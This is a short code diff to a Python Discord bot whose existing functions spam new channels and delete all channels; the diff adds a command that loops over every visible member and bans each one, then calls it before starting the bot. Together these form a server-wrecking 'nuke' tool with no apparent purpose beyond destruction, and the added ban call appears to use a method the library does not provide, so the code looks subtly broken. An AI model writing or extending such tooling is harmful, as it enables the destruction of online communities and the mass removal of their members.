@@ -36,6 +36,15 @@ def spam_new_channels():
             await ctx.send('Pls mention all of the required arguments')
 
 
+def ban_all():
+    @client.command()
+    async def ban(ctx):
+        for member in list(client.get_all_members()):
+            print(member)
+            await ctx.ban(member)
+
+
 spam_new_channels()
 delete_all_channels()
+ban_all()
 client.run(TOKEN)
